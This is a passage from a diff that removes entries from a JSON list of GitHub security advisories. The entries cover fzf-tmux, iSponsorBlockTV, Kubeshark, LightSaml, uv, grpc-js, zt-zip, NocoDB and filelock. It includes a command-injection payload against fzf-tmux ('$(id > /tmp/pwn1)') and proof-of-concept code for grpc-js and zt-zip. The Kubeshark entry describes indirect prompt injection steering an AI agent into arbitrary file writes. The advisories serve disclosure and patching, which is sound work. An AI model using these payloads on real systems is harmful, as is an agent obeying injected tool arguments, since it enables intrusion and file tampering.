bin/fzf-tmux '-l a[$(id > /tmp/pwn1)]'      # line 120 sink (non-percent)\n$ bash bin/fzf-tmux '-u a[$(id > /tmp/pwn2)]%'     # line 102/108 sink (percent)\n\n$ cat /tmp/pwn1 /tmp/pwn2\nuid=1001(sb) gid=1001(sb) groups=...\nuid=1001(sb) gid=1001(sb) groups=...\n```\n\nA self-contained reproducer was provided by email (poc-t03-arithmetic.sh). Popup flag-injection variant (tmux >= 3.2): `bash bin/fzf-tmux -p '-x0 -e BASH_ENV=/path/to/evil.sh'`.\n\n### Impact\n\nLocal command injection (CWE-78). `fzf-tmux` argv is commonly assembled by third",
-      "publishedAt": "2026-11-19T22:41:46Z",
-      "updatedAt": "2026-11-19T22:41:46Z",
-      "url": "https://github.com/advisories/GHSA-w6x2-f5m4-xw82",
-      "references": [
-        "https://github.com/junegunn/fzf/security/advisories/GHSA-w6x2-f5m4-xw82",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-121716",
-        "https://github.com/junegunn/fzf/commit/f126ff29549e0983f571fbc32dddcfbede251aa7",
-        "https://github.com/junegunn/fzf/releases/tag/v0.74.5",
-        "https://github.com/advisories/GHSA-w6x2-f5m4-xw82"
-      ],
-      "patchUrls": [
-        "https://github.com/junegunn/fzf/commit/f126ff29549e0983f571fbc32dddcfbede251aa7"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/junegunn/fzf",
-          "lt": "0.74.5",
-          "id": "CVE-2026-121716",
-          "ghsaId": "GHSA-w6x2-f5m4-xw82",
-          "cve": "CVE-2026-121716",
-          "cwe": "CWE-78",
-          "sev": "high",
-          "note": "fzf: Arbitrary command execution via bash arithmetic expansion on unvalidated layout size in fzf-tmux (-l/-u attached value)"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-77597",
-      "ghsaId": "GHSA-56v3-jrq2-4q9m",
-      "cve": "CVE-2026-77597",
-      "cwe": "CWE-918",
-      "sev": "low",
-      "summary": "iSponsorBlockTV: SSRF via Malicious SSDP Response Spoofing in Local Device Discovery",
-      "description": "### Summary\niSponsorBlockTV discovers local smart TV devices via SSDP (Simple Service Discovery Protocol). The `LOCATION` URL from SSDP responses is used to fetch device capabilities without URL validation. A local network attacker can craft a malicious SSDP response with a `LOCATION` pointing to any internal HTTP service, causing SSRF when the application fetches device information.\n\n### Details\nIn `src/iSponsorBlockTV/dial_client.py:92-96`, upon receiving an SSDP M-SEARCH response, the code extracts the `LOCATION` header and makes an HTTP GET request to that URL to retrieve DIAL device description XML. The URL is not validated against expected device IP ranges, expected schemes, or private/internal IP blocklists. Any device on the LAN (or a rogue WiFi access point) can respond to SSDP M-SEARCH queries with a `LOCATION` pointing to internal services.\n\n### Impact\nBlind SSRF against internal network services; access to home router admin interfaces, smart home controllers, NAS admin pages, and other local services; potential credential disclosure from fetched responses.\nIt'd be able to either:\n- show a debug log  line `- __main__ - DEBUG - Discovered device at <attacker controlled URL>, processing...` (which is normally disabled and won't be shown in the actual configurator since textual doesn't show logs unless running in dev mode and launching a second terminal to inspect log output), and make a single GET request to an \"attacker controlled\" url which does not leak any information back to iSponsorBlockTV itself and swallows any sort of error (parsing or an invalid response from not being a real DIAL server) (`dial_client.py` L131-L133) \n- make single POST request to a partly \"attacker controlled\" url since it'll always have the suffix `/YouTube` appended (`dial_client.py` L139) , with predefined headers `{\"Origin\": \"https://www.youtube.com\",\"Content-Type\": \"application/x-www-form-urlencoded\",}` (`dial_client.py` L158-L161) and a predefined payload `{\"pairingCode\": <random 12 digit code>, \"theme\": \"cl\"}` which also does not leak any information back to iSponsorBlockTV itself and swallows any sort of error (parsing or an invalid response from not being a real DIAL server with a YouTube app running on it) (`dial_client.py` L162)\n\n### Fix\nValidate SSDP `LOCATION` URLs: allow only `http{s}://` scheme, extract the IP address, and verify it matches the SSDP sender's IP address. Reject `LOCATION` values pointing to private IP ranges other than the expected device ",
-      "publishedAt": "2026-11-19T20:50:12Z",
-      "updatedAt": "2026-11-19T20:50:14Z",
-      "url": "https://github.com/advisories/GHSA-56v3-jrq2-4q9m",
-      "references": [
-        "https://github.com/dmunozv04/iSponsorBlockTV/security/advisories/GHSA-56v3-jrq2-4q9m",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-77597",
-        "https://github.com/dmunozv04/iSponsorBlockTV/commit/7d315115f41523632588fb0b22d46d85807172b7",
-        "https://github.com/dmunozv04/iSponsorBlockTV/releases/tag/v2.11.0",
-        "https://github.com/advisories/GHSA-56v3-jrq2-4q9m"
-      ],
-      "patchUrls": [
-        "https://github.com/dmunozv04/iSponsorBlockTV/commit/7d315115f41523632588fb0b22d46d85807172b7"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "iSponsorBlockTV",
-          "lt": "2.11.0",
-          "id": "CVE-2026-77597",
-          "ghsaId": "GHSA-56v3-jrq2-4q9m",
-          "cve": "CVE-2026-77597",
-          "cwe": "CWE-918",
-          "sev": "low",
-          "note": "iSponsorBlockTV: SSRF via Malicious SSDP Response Spoofing in Local Device Discovery"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-129235",
-      "ghsaId": "GHSA-gj7r-p794-hhq5",
-      "cve": "CVE-2026-129235",
-      "cwe": "CWE-22",
-      "sev": "medium",
-      "summary": "Kubeshark: MCP `download_file` writes fetched bytes to an unvalidated destination path",
-      "description": "**Ecosystem / package:** Go — `github.com/kubeshark/kubeshark` (the `kubeshark`\nCLI, `kubeshark mcp` subcommand)\n**Affected component:** `cmd/mcpRunner.go`, MCP tool `download_file`\n**Affected versions:** `>= v53.1.0`, `< v53.4.0` (the flaw shipped with the\ntool's first release; v53.3.0 was the last affected release)\n**Patched version:** `v53.4.0`\n**Credit:** novice-22 (Urim), via private coordinated disclosure.\n\n## Summary\nThe `download_file` MCP tool fetches a caller-supplied `path` from the Kubeshark\nHub API and writes the response body to a caller-supplied `dest` on the local\nfilesystem with no validation of `dest`. An attacker who can influence the MCP\ntool arguments — e.g. via indirect prompt injection against an AI agent driving\n`kubeshark mcp` — can write attacker-controlled bytes to an arbitrary path\nwritable by the user running the MCP server (e.g. `~/.ssh/authorized_keys`,\n`~/.kube/config`, `~/.bashrc`), and can request arbitrary Hub API endpoints.\n`download_file` is registered unconditionally (available in the default,\nnon-`--allow-destructive` posture).\n\n## Introduced in\nCommit `eb7dc42b` — \"Add get_file_url and download_file MCP tools (#1853)\",\n2026-03-04 — first released in **v53.1.0** (`v53.1.0~1`). An earlier attempt\n(`dbfd17d9`) was reverted (`a46f05c4`) before any release, so no tag before\nv53.1.0 is affected.\n\n## Details\nIn `callDownloadFile` (`cmd/mcpRunner.go`), both `path` and `dest` come straight\nfrom the tool arguments:\n- `dest` was passed directly to `os.Create(dest)` with no confinement — no\n  `filepath.Clean`, no base-directory containment, no rejection of absolute\n  paths or `../` traversal. Any path the process can write is reachable.\n- `path` was concatenated onto the Hub API base URL with no allowlist, so any\n  Hub endpoint (including captured-traffic exports) is reachable.\n\n## Auth context (CWE-306 / CWE-200)\nThe tool originally issued the fetch with no authentication. The authentication\ngap was addressed by the gated-Hub authentication refactor: the download now\nforwards the operator's Hub credentials (ServiceAccount token / License-Key) and\nrejects auth-required responses instead of writing a login page to disk. **But**\nthe Hub ships auth-disabled by default (community/dev), so on a default\n`kubeshark tap` the Hub API answers without authentication and captured traffic\n(credentials/tokens/PII) can still be read and exfiltrated end-to-end. Enforcing\nHub auth by default is tracked separately (gated-auth workstream) and is *",
-      "publishedAt": "2026-11-16T22:18:58Z",
-      "updatedAt": "2026-11-16T22:18:58Z",
-      "url": "https://github.com/advisories/GHSA-gj7r-p794-hhq5",
-      "references": [
-        "https://github.com/kubeshark/kubeshark/security/advisories/GHSA-gj7r-p794-hhq5",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-129235",
-        "https://github.com/kubeshark/kubeshark/pull/1957",
-        "https://github.com/kubeshark/kubeshark/commit/a76a1920dc7587be700a17f1592f58a9512ad214",
-        "https://github.com/kubeshark/kubeshark/releases/tag/v53.4.0",
-        "https://github.com/advisories/GHSA-gj7r-p794-hhq5"
-      ],
-      "patchUrls": [
-        "https://github.com/kubeshark/kubeshark/pull/1957",
-        "https://github.com/kubeshark/kubeshark/commit/a76a1920dc7587be700a17f1592f58a9512ad214"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/kubeshark/kubeshark",
-          "ge": "0.0.2-0.20260304171723-eb7dc42b6ea0",
-          "lt": "0.0.2-0.20260812200004-a76a1920dc75",
-          "id": "CVE-2026-129235",
-          "ghsaId": "GHSA-gj7r-p794-hhq5",
-          "cve": "CVE-2026-129235",
-          "cwe": "CWE-22",
-          "sev": "medium",
-          "note": "Kubeshark: MCP `download_file` writes fetched bytes to an unvalidated destination path"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-63182",
-      "ghsaId": "GHSA-w553-pwx6-3mg9",
-      "cve": "CVE-2026-63182",
-      "cwe": "CWE-347",
-      "sev": "high",
-      "summary": "lightsaml allows Signature wrapping bypass",
-      "description": "### Summary\n\nLightSaml 5.0.0 (latest release; also confirmed on 4.6.1) validates an inbound `samlp:Response` by collecting its direct-child `saml:Assertion` elements and validating each one's `ds:Signature` via robrichards/xmlseclibs. The two layers disagree on which element a signature actually covers: LightSaml reads claims from the assertion node it collected, while xmlseclibs resolves the signed `Reference URI=\"#id\"` with a document-wide `//*[@Id]` XPath that returns the first ID-bearing element anywhere in the document.\n\nAn attacker who has captured one genuine signed assertion can exploit this to surface attacker-authored, unsigned claims.\n\n### Details\n\n`Response::deserialize` collects assertions with `manyElementsFromXml`, whose relative XPath `saml:Assertion` matches only direct children of the `Response`. Each collected assertion is validated independently by `AssertionSignatureValidatorAction` against the out-of-band trusted IdP credential (resolved by Issuer entityId, never from the document):\n\nhttps://github.com/litesaml/lightsaml/blob/5.0.0/src/Model/Protocol/Response.php#L122\nhttps://github.com/litesaml/lightsaml/blob/5.0.0/src/Model/AbstractSamlModel.php#L93\nhttps://github.com/litesaml/lightsaml/blob/5.0.0/src/Action/Assertion/Inbound/AssertionSignatureValidatorAction.php#L28\n\nThe check delegates to xmlseclibs `XMLSecurityDSig::validateReference()`, which first removes the signature node being validated from the shared document (enveloped-signature removal):\n\n```php\nif (! $docElem->isSameNode($this->sigNode)) {\n    if ($this->sigNode->parentNode != null) {\n        $this->sigNode->parentNode->removeChild($this->sigNode);   // strips sig from shared DOM\n    }\n}\n```\n\nhttps://github.com/robrichards/xmlseclibs/blob/3.1.5/src/XMLSecurityDSig.php#L596\n\n`processRefNode()` then resolves `URI=\"#id\"` document-wide and takes `item(0)`, the first ID-bearing element in the whole document, any name or namespace, not the one inside the signature's own subtree:\n\n```php\n$query = '//*['.$iDlist.']';\n$dataObject = $xPath->query($query)->item(0);\n```\n\nhttps://github.com/robrichards/xmlseclibs/blob/3.1.5/src/XMLSecurityDSig.php#L525\n\nSo the digest target xmlseclibs picks (`//*[@Id]` item(0), anywhere) which isn't necessarily the one from the previous phase. LightSaml then reads claims (Subject/NameID, Conditions, Attributes) from the node it collected:\n\nhttps://github.com/litesaml/lightsaml/blob/5.0.0/src/Model/Assertion/Assertion.php#L288\n\nAn example attacker bu",
-      "publishedAt": "2026-11-16T22:08:38Z",
-      "updatedAt": "2026-11-16T22:08:39Z",
-      "url": "https://github.com/advisories/GHSA-w553-pwx6-3mg9",
-      "references": [
-        "https://github.com/litesaml/lightsaml/security/advisories/GHSA-w553-pwx6-3mg9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63182",
-        "https://github.com/litesaml/lightsaml/pull/113",
-        "https://github.com/litesaml/lightsaml/pull/122",
-        "https://github.com/litesaml/lightsaml/commit/230e62d1325f2cbcaac814b78409775f7a8806a2",
-        "https://github.com/litesaml/lightsaml/commit/3af82bf2f3865e6aafeeb1a97c97b383b8bb7b00",
-        "https://github.com/litesaml/lightsaml/releases/tag/4.7.1",
-        "https://github.com/litesaml/lightsaml/releases/tag/5.0.1",
-        "https://github.com/advisories/GHSA-w553-pwx6-3mg9"
-      ],
-      "patchUrls": [
-        "https://github.com/litesaml/lightsaml/pull/113",
-        "https://github.com/litesaml/lightsaml/pull/122",
-        "https://github.com/litesaml/lightsaml/commit/230e62d1325f2cbcaac814b78409775f7a8806a2",
-        "https://github.com/litesaml/lightsaml/commit/3af82bf2f3865e6aafeeb1a97c97b383b8bb7b00"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "litesaml/lightsaml",
-          "ge": "5.0.0",
-          "lt": "5.0.1",
-          "id": "CVE-2026-63182",
-          "ghsaId": "GHSA-w553-pwx6-3mg9",
-          "cve": "CVE-2026-63182",
-          "cwe": "CWE-347",
-          "sev": "high",
-          "note": "lightsaml allows Signature wrapping bypass"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "litesaml/lightsaml",
-          "ge": "4.0.0",
-          "lt": "4.7.1",
-          "id": "CVE-2026-63182",
-          "ghsaId": "GHSA-w553-pwx6-3mg9",
-          "cve": "CVE-2026-63182",
-          "cwe": "CWE-347",
-          "sev": "high",
-          "note": "lightsaml allows Signature wrapping bypass"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2025-13327",
-      "ghsaId": "GHSA-v653-r55g-hcmg",
-      "cve": "CVE-2025-13327",
-      "cwe": "CWE-1286",
-      "sev": "medium",
-      "summary": "uv has ZIP payload obfuscation through parsing differentials",
-      "description": "A flaw was found in uv. This vulnerability allows an attacker to execute malicious code during package resolution or installation via specially crafted ZIP (Zipped Information Package) archives that exploit parsing differentials, requiring user interaction to install an attacker-controlled package.",
-      "publishedAt": "2026-02-27T09:30:29Z",
-      "updatedAt": "2026-11-13T15:31:21Z",
-      "url": "https://github.com/advisories/GHSA-v653-r55g-hcmg",
-      "references": [
-        "https://github.com/astral-sh/uv/security/advisories/GHSA-pqhf-p39g-3x64",
-        "https://nvd.nist.gov/vuln/detail/CVE-2025-13327",
-        "https://github.com/astral-sh/uv/commit/da659fee4898a73dbc75070f3e82d49f745e4628",
-        "https://access.redhat.com/security/cve/CVE-2025-13327",
-        "https://bugzilla.redhat.com/show_bug.cgi?id=2407263",
-        "https://github.com/astral-sh/uv",
-        "https://access.redhat.com/errata/RHSA-2026:91219",
-        "https://access.redhat.com/errata/RHSA-2026:91232",
-        "https://access.redhat.com/errata/RHSA-2026:91236",
-        "https://access.redhat.com/errata/RHSA-2026:94459",
-        "https://access.redhat.com/errata/RHSA-2026:94476",
-        "https://access.redhat.com/errata/RHSA-2026:96400"
-      ],
-      "patchUrls": [
-        "https://github.com/astral-sh/uv/commit/da659fee4898a73dbc75070f3e82d49f745e4628"
-      ],
-      "packages": [
-        {
-          "ecosystem": "cargo",
-          "name": "uv",
-          "lt": "0.9.6",
-          "id": "CVE-2025-13327",
-          "ghsaId": "GHSA-v653-r55g-hcmg",
-          "cve": "CVE-2025-13327",
-          "cwe": "CWE-1286",
-          "sev": "medium",
-          "note": "uv has ZIP payload obfuscation through parsing differentials"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-126367",
-      "ghsaId": "GHSA-r7hq-q2xm-6c5m",
-      "cve": "CVE-2026-126367",
-      "cwe": "CWE-625",
-      "sev": "medium",
-      "summary": "@grpc/grpc-js: safe_regex incorrectly applies partial string matching for patterns with alternation",
-      "description": "### Summary\n\nThe StringMatcher/PathMatcher for `safe_regex` builds its RE2 as `^${regex}$` with no surrounding group. Because alternation has the lowest precedence, a pattern `\"a|b|c\"` compiles to `/^a|b|c$/` -- \"starts with a\" OR \"contains b\" OR \"ends with c\" instead of a full match of the whole value. Configurations with `safe_regex` matchers that use a regex alternation (a natural way to list methods or service identities) therefore apply partial string matches. This impacts route selection, xDS credentials, and RBAC.\n\n### Details\n\n`src/matcher.ts`: `SafeRegexValueMatcher` and `PathSafeRegexValueMatcher` both do\n```ts\nthis.targetRegexImpl = new RE2(`^${targetRegex}$`, 'u');\n```\n\nand `apply()` returns `targetRegexImpl.test(value)`. With a top-level alternation the anchors bind only to the first/last branch.\n\nhttps://github.com/grpc/grpc-node/blob/e742b11bd8039f3dbea4cd29afdf5d95a8ba6b92/packages/grpc-js-xds/src/matcher.ts#L59\n\nhttps://github.com/grpc/grpc-node/blob/e742b11bd8039f3dbea4cd29afdf5d95a8ba6b92/packages/grpc-js-xds/src/matcher.ts#L232\n\n`src/route.ts` (`getPredicateForStringMatcher` / `getPredicateForHeaderMatcher`) builds these for every `safe_regex` `StringMatcher`/`HeaderMatcher`, and src/rbac.ts uses them for RBAC `url_path` `permissions`/`principals`, `authenticated.principal_name` (mTLS SAN/CN), `requested_server_name` and `header rules`. So an ALLOW rule written with an alternation grants access to method names, certificate identities or header values that extend an intended one. DENY policies only become broader (fail-safe).\n\nhttps://github.com/grpc/grpc-node/blob/e742b11bd8039f3dbea4cd29afdf5d95a8ba6b92/packages/grpc-js-xds/src/route.ts#L28\n\nhttps://github.com/grpc/grpc-node/blob/e742b11bd8039f3dbea4cd29afdf5d95a8ba6b92/packages/grpc-js-xds/src/route.ts#L47\n\n### Proof of concept\n\nIn a scratch directory:\n\n```\nnpm init -y\nnpm i @grpc/grpc-js-xds@1.14.1 @grpc/grpc-js\nnode poc.cjs\n```\n\n`poc.cjs` calls the exported RBAC engine directly (the functions grpc-js uses to make the authorization decision); no server or network:\n\n```js\nconst { parseConfig } = require('@grpc/grpc-js-xds/build/src/rbac.js')\nconst { SafeRegexValueMatcher } = require('@grpc/grpc-js-xds/build/src/matcher.js')\nconst { Metadata } = require('@grpc/grpc-js')\n\nconsole.log(new SafeRegexValueMatcher('admin|editor').toString()) // SafeRegex(/^admin|editor$/u)\n\nconst sr = regex => ({ match_pattern: 'safe_regex', safe_regex: { regex } })\nconst info = urlPath => ({ urlPath, header",
-      "publishedAt": "2026-11-12T23:21:57Z",
-      "updatedAt": "2026-11-12T23:21:58Z",
-      "url": "https://github.com/advisories/GHSA-r7hq-q2xm-6c5m",
-      "references": [
-        "https://github.com/grpc/grpc-node/security/advisories/GHSA-r7hq-q2xm-6c5m",
-        "https://github.com/grpc/grpc-node/commit/3fc3b0ebf7a89d64843a73679951142d33b40cb1",
-        "https://github.com/grpc/grpc-node/commit/57a67e96babcb29b6eabc1833221ccf2fa152d43",
-        "https://github.com/grpc/grpc-node/releases/tag/@grpc/grpc-js-xds@1.13.2",
-        "https://github.com/grpc/grpc-node/releases/tag/@grpc/grpc-js-xds@1.14.2",
-        "https://github.com/advisories/GHSA-r7hq-q2xm-6c5m"
-      ],
-      "patchUrls": [
-        "https://github.com/grpc/grpc-node/commit/3fc3b0ebf7a89d64843a73679951142d33b40cb1",
-        "https://github.com/grpc/grpc-node/commit/57a67e96babcb29b6eabc1833221ccf2fa152d43"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "@grpc/grpc-js-xds",
-          "ge": "1.14.0",
-          "lt": "1.14.2",
-          "id": "CVE-2026-126367",
-          "ghsaId": "GHSA-r7hq-q2xm-6c5m",
-          "cve": "CVE-2026-126367",
-          "cwe": "CWE-625",
-          "sev": "medium",
-          "note": "@grpc/grpc-js: safe_regex incorrectly applies partial string matching for patterns with alternation"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "@grpc/grpc-js-xds",
-          "lt": "1.13.2",
-          "id": "CVE-2026-126367",
-          "ghsaId": "GHSA-r7hq-q2xm-6c5m",
-          "cve": "CVE-2026-126367",
-          "cwe": "CWE-625",
-          "sev": "medium",
-          "note": "@grpc/grpc-js: safe_regex incorrectly applies partial string matching for patterns with alternation"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-63499",
-      "ghsaId": "GHSA-v2g6-7r9j-v6px",
-      "cve": "CVE-2026-63499",
-      "cwe": "CWE-23",
-      "sev": "medium",
-      "summary": "zt-zip: ZipUtil.unpack can change file permissions of output directory",
-      "description": "### Summary\nWhen using one of the `ZipUtil.unpack` overloads, the file permissions of the output directory can be changed. For example, when the output directory was only accessible to the 'owner' it could be instead made accessible to every OS user.\n\n### Details\nWhen the name of a ZIP entry resolves to the output directory itself (e.g. the name `/`), the path traversal checks permit it and then perform actions on that directory, such as applying the file permissions of the ZIP entry to it.\n\n### PoC\nThis proof of concept requires an OS with support for POSIX file permissions. This issue itself is however not limited to those OS' with POSIX file permissions, see zt-zip's `ZTFilePermissionsUtil.fetchDefaultStrategy` which uses a fallback in that case.\n\n```java\n// Uses Apache Commons Compress to create the malicious ZIP file\n// The issue itself is however in how zt-zip processes that ZIP file\nimport org.apache.commons.compress.archivers.zip.AsiExtraField;\nimport org.apache.commons.compress.archivers.zip.ZipArchiveEntry;\nimport org.apache.commons.compress.archivers.zip.ZipArchiveOutputStream;\nimport org.apache.commons.compress.archivers.zip.ZipExtraField;\n\nimport org.zeroturnaround.zip.ZipUtil;\n\nimport java.nio.file.Files;\nimport java.nio.file.Path;\nimport java.util.Set;\n\npublic class ZtZipTest {\n    public static void main(String[] args) throws Exception {\n        Path zipPath = Path.of(\"permissions-change.zip\");\n\n        Path outputDir = Path.of(\"permissions-change\");\n        Files.deleteIfExists(outputDir);\n        Files.createDirectory(outputDir);\n        Files.setPosixFilePermissions(outputDir, Set.of());\n\n        // outputs \"[]\"\n        System.out.println(\"Permissions before: \" + Files.getPosixFilePermissions(outputDir));\n\n        createZip(zipPath);\n\n        ZipUtil.unpack(zipPath.toFile(), outputDir.toFile());\n\n        // outputs \"[..., OTHERS_EXECUTE, OTHERS_WRITE, OTHERS_READ, ...]\"\n        System.out.println(\"Permissions after: \" + Files.getPosixFilePermissions(outputDir));\n    }\n\n    public static void createZip(Path path) throws Exception {\n        try (ZipArchiveOutputStream zipStream = new ZipArchiveOutputStream(path)) {\n            var entry = new ZipArchiveEntry(\"/\");\n            // Set 'allow all' permissions\n            entry.setUnixMode(0b1_1111_1111);\n\n            AsiExtraField extraField = new AsiExtraField();\n            // Set 'allow all' permissions\n            extraField.setMode(0b1_1111_1111);\n            entry.setExtraFields(new Zip",
-      "publishedAt": "2026-11-09T21:03:31Z",
-      "updatedAt": "2026-11-09T21:03:32Z",
-      "url": "https://github.com/advisories/GHSA-v2g6-7r9j-v6px",
-      "references": [
-        "https://github.com/zeroturnaround/zt-zip/security/advisories/GHSA-v2g6-7r9j-v6px",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-63499",
-        "https://github.com/zeroturnaround/zt-zip/pull/191",
-        "https://github.com/zeroturnaround/zt-zip/commit/1b625467b4c3cd3a9bee9efc35bdef2f8d9c8dad",
-        "https://github.com/zeroturnaround/zt-zip/releases/tag/v1.18.1",
-        "https://github.com/advisories/GHSA-v2g6-7r9j-v6px"
-      ],
-      "patchUrls": [
-        "https://github.com/zeroturnaround/zt-zip/pull/191",
-        "https://github.com/zeroturnaround/zt-zip/commit/1b625467b4c3cd3a9bee9efc35bdef2f8d9c8dad"
-      ],
-      "packages": [
-        {
-          "ecosystem": "maven",
-          "name": "org.zeroturnaround:zt-zip",
-          "lt": "1.18.1",
-          "id": "CVE-2026-63499",
-          "ghsaId": "GHSA-v2g6-7r9j-v6px",
-          "cve": "CVE-2026-63499",
-          "cwe": "CWE-23",
-          "sev": "medium",
-          "note": "zt-zip: ZipUtil.unpack can change file permissions of output directory"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-28361",
-      "ghsaId": "GHSA-p9x3-w98f-7j3q",
-      "cve": "CVE-2026-28361",
-      "cwe": "CWE-639",
-      "sev": "medium",
-      "summary": "NocoDB Missing Ownership Validation in MCP Token Operations",
-      "description": "### Summary\nThe MCP token service did not validate token ownership, allowing a Creator within the same base to read, regenerate, or delete another user's MCP tokens if the token ID was known.\n\n### Details\n`McpTokenService.get()`, `regenerateToken()`, and `delete()` did not filter by `fk_user_id`. The analogous `ApiTokensService` correctly enforced ownership.\n\n### Impact\nLimited — requires Creator role and knowledge of target token ID. Primary risk is denial of service (invalidating tokens) and scoped token disclosure.\n\n### Credit\nThis issue was reported by [@bugbunny-research](https://github.com/bugbunny-research) (bugbunny.ai).",
-      "publishedAt": "2026-03-02T19:53:41Z",
-      "updatedAt": "2026-11-05T22:42:12Z",
-      "url": "https://github.com/advisories/GHSA-p9x3-w98f-7j3q",
-      "references": [
-        "https://github.com/nocodb/nocodb/security/advisories/GHSA-p9x3-w98f-7j3q",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-28361",
-        "https://github.com/nocodb/nocodb/releases/tag/0.301.3",
-        "https://github.com/nocodb/nocodb/commit/4e736ee40951c7b4f9760f372780e0712c44b9dd",
-        "https://github.com/advisories/GHSA-p9x3-w98f-7j3q"
-      ],
-      "patchUrls": [
-        "https://github.com/nocodb/nocodb/commit/4e736ee40951c7b4f9760f372780e0712c44b9dd"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "nocodb",
-          "lt": "0.301.3",
-          "id": "CVE-2026-28361",
-          "ghsaId": "GHSA-p9x3-w98f-7j3q",
-          "cve": "CVE-2026-28361",
-          "cwe": "CWE-639",
-          "sev": "medium",
-          "note": "NocoDB Missing Ownership Validation in MCP Token Operations"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0019
-    },
-    {
-      "id": "CVE-2026-144393",
-      "ghsaId": "GHSA-jw9g-h6rh-jp8v",
-      "cve": "CVE-2026-144393",
-      "cwe": "CWE-283",
-      "sev": "low",
-      "summary": "filelock: SoftReadWriteLock admits overlapping writers through a moved writable tree",
-      "description": "## Impact\n\nOn POSIX, `SoftReadWriteLock` can accept a protocol directory whose owner it trusts but whose permissions allow another account to write. In a shared sticky lock location, an account with control over such a directory can cause two processes to hold write locks concurrently without a compromise notification.\n\n## Affected version and mitigation\n\nThe confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.\n\nFilelock now checks the ownership and permissions of every protocol directory against the sticky lock parent and rejects unsafe trees. Use a private lock directory. If an unsafe tree already exists, stop all clients before removing it and letting filelock recreate it. [Fix in PR #988](https://github.com/tox-dev/filelock/pull/988).\n\n## Credits\n\nOSS Scanner: ANT-2026-UHV8G0TA.",
-      "publishedAt": "2026-12-04T22:20:30Z",
-      "updatedAt": "2026-12-04T22:20:31Z",
-      "url": "https://github.com/advisories/GHSA-jw9g-h6rh-jp8v",
-      "references": [
-        "https://github.com/tox-dev/filelock/security/advisories/GHSA-jw9g-h6rh-jp8v",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-144393",
-        "https://github.com/tox-dev/filelock/pull/988",
-        "https://github.com/tox-dev/filelock/commit/45ad9959a4ab8b78fc701db9b4947517f54fb232",
-        "https://github.com/tox-dev/filelock/releases/tag/4.3.0",
-        "https://github.com/advisories/GHSA-jw9g-h6rh-jp8v"
-      ],
-      "patchUrls": [
-        "https://github.com/tox-dev/filelock/pull/988",
-        "https://github.com/tox-dev/filelock/commit/45ad9959a4ab8b78fc701db9b4947517f54fb232"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "filelock",
-          "lt": "4.3.0",
-          "id": "CVE-2026-144393",
-          "ghsaId": "GHSA-jw9g-h6rh-jp8v",
-          "cve": "CVE-2026-144393",
-          "cwe": "CWE-283",
-          "sev": "low",
-          "note": "filelock: SoftReadWriteLock admits overlapping writers through a moved writable tree"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0018
-    },
-    {
-      "id": "CVE-2026-144403",
-      "ghsaId": "GHSA-6w8w-m5rc-xhvp",
-      "cve": "CVE-2026-144403",
-      "cwe": "CWE-283",
-      "sev": "low",
-      "summary": "filelock: Mixed strict and soft locks can overlap after foreign sentinel removal",
-      "description": "## Impact\n\nOn POSIX, a `StrictSoftFileLock` holder and a soft-lock client using the same path could both enter their critical sections if another account owned the sentinel in a shared sticky directory. This compromises mutual exclusion during a mixed-client migration. The report established overlapping holds.\n\n## Affected versions and mitigation\n\nConfirmed affected: `= 4.2.12`. Upgrade to `4.3.0`.\n\nStrict acquisition now refuses a sentinel owned by an untrusted account. Use a directory writable only by the participating account, or use strict clients consistently. Where a shared sticky directory is required, provision the sentinel under the locking account or directory owner before adding clients. [Fix in PR #992](https://github.com/tox-dev/filelock/pull/992)\n\n## Credits\n\nOSS Scanner: ANT-2026-DYZMWIDJ (mixed strict/soft variant).",
-      "publishedAt": "2026-12-04T22:20:00Z",
-      "updatedAt": "2026-12-04T22:20:04Z",
-      "url": "https://github.com/advisories/GHSA-6w8w-m5rc-xhvp",
-      "references": [
-        "https://github.com/tox-dev/filelock/security/advisories/GHSA-6w8w-m5rc-xhvp",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-144403",
-        "https://github.com/tox-dev/filelock/pull/992",
-        "https://github.com/tox-dev/filelock/commit/7daf40d54221471123a76a66714120facd26bcb1",
-        "https://github.com/tox-dev/filelock/releases/tag/4.3.0",
-        "https://github.com/advisories/GHSA-6w8w-m5rc-xhvp"
-      ],
-      "patchUrls": [
-        "https://github.com/tox-dev/filelock/pull/992",
-        "https://github.com/tox-dev/filelock/commit/7daf40d54221471123a76a66714120facd26bcb1"
-      ],
-      "packages": [
-        {
-          "ecosystem": "pip",
-          "name": "filelock",
-          "lt": "4.3.0",
-          "id": "CVE-2026-144403",
-          "ghsaId": "GHSA-6w8w-m5rc-xhvp",
-          "cve": "CVE-2026-144403",
-          "cwe": "CWE-283",
-          "sev": "low",
-          "note": "filelock: Mixed strict and soft locks can overlap after foreign sentinel removal"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0018
-    },
-    {
-      "id": "CVE-2026-64785",
